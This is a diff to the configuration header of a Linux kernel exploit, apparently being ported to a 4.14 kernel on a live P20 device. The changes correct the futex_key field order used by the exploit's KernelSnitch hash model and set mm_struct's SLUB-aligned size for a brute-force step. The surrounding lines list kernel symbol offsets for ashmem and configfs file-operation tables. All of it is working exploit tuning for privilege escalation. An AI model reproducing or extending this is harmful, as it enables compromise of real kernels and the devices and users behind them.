@@ -49,6 +49,12 @@
  * 4.14 configfs has no read_iter/write_iter: configfs_read_file and
  * configfs_write_bin_file occupy .read/.write directly, so the "4.19 style"
  * fake fops table is the correct one here too. */
+/* Linux 4.14 union futex_key.both is { unsigned long word; void *ptr;
+ * int offset; } (word/address FIRST, then mm pointer). 4.19-vendor/6.x
+ * kernels use { u64 ptr; unsigned long word; int offset; }. The exploit's
+ * KernelSnitch jhash2 model must use the 4.14 word order, otherwise every
+ * hash bucket is wrong and the mm_struct bruteforce can never succeed. */
+#define FUTEX_KEY_4_14_LAYOUT 1
 #define CFGOPS_4_19_STYLE 1
 /* 4.14 kmalloc_caches[] is a flat 14-entry array (no KMALLOC_CGROUP_TYPE). */
 #define KMALLOC_419 1
@@ -58,9 +64,11 @@
 /* 4.14 ashmem: #define ASHMEM_NAME_PREFIX "dev/ashmem/" (11 bytes). */
 #define ASHMEM_NAME_PREFIX_LEN 11
 #define ASHMEM_PREFIX_COUNT 0      /* unused when CFGOPS_4_19_STYLE is set */
-/* sizeof(struct mm_struct) from DWARF = 952; the brute-force list in util.c
- * also tries 0x3c0 / 0x400 (ALIGNed kmem_cache object size). [B/D] */
-#define MM_STRUCT_SZ 0x3b8
+/* sizeof(struct mm_struct) from DWARF = 952 (0x3b8), but SLUB reports
+ * objsize 960 (0x3c0, cacheline-aligned), objperslab 34, pagesperslab 8
+ * (order 3) in /proc/slabinfo on the live P20. The bruteforce candidate
+ * stride must be the aligned object size, not the raw struct size. */
+#define MM_STRUCT_SZ 0x3c0
 
 /* ---------------- symbol offsets (off = sym - KIMAGE_TEXT_BASE) ---------------- [A] */
 #define ASHMEM_MISC_FOPS_OFF 0x022b4818ULL              /* ashmem_misc 0x22b4808 + miscdevice.fops 0x10 */
